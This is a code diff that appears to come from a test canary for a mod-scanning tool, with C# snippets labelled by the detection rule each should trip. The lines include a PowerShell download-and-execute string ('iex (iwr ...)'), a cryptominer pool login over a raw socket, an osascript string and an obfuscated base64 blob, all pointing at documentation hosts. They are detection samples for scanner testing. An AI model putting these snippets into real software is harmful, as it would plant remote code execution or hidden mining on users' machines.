@@ -114,6 +114,14 @@ namespace ModScanCanary
         // shell-string: PowerShell cmdlets, which in-process PowerShell needs no powershell.exe for
         static string Cmdlets() => "iex (iwr https://example.org/canary)";
 
+        // mining: an in-process miner's pool login over a raw socket (the pool is a documentation host)
+        static void Mine()
+        {
+            var s = new System.Net.Sockets.TcpClient("pool.example.org", 3333).GetStream();
+            var login = System.Text.Encoding.ASCII.GetBytes("{\"id\":1,\"method\":\"mining.subscribe\",\"params\":[]}\n");
+            s.Write(login, 0, login.Length);
+        }
+
         // api-by-name, raw-ip, long-base64, shell-string on its own
         static Type ByName() => Type.GetType("System.Diagnostics.Process");
         static string[] Strings() => new[] { "203.0.113.7", "osascript -e canary", "bjQLnP+zepicpUTmu3gKLHiQHT+zNzh2hRGjBhevoB1L9RIvNEVUxTveLruM0rfj0WAK1jHDhaXXzOI8d4VFmtvBtMkA/+SNV1tdpcY4BAEl9l2w/j4kSUt26phkV9mGCE/tCLl4r019GWp0RqhrWACeY2thHbFiEbZamq3/KcXlLZxQjFAjRzRNjAetkcvWBor8df9ikvBioJyjgcieced7mprp4wsNvbb1EKJk753ngVAde2uSronrBZxat0PbZ1humPrSfaC5lovAOaHvNMk5ubjlI6i++J1HhgjF7PbKNYdY9tJ+bPRScpN5d6dI/Yg5HbZ5ztp9x78fAF7oeb7q13mUz1czQewXtYu/frNNJxHJk8HZdrEosxiNwYKaK0w0L1Qz6+WRodp34BPRtyR1Vi1IV43Ki4S6xmUcPLk=" };
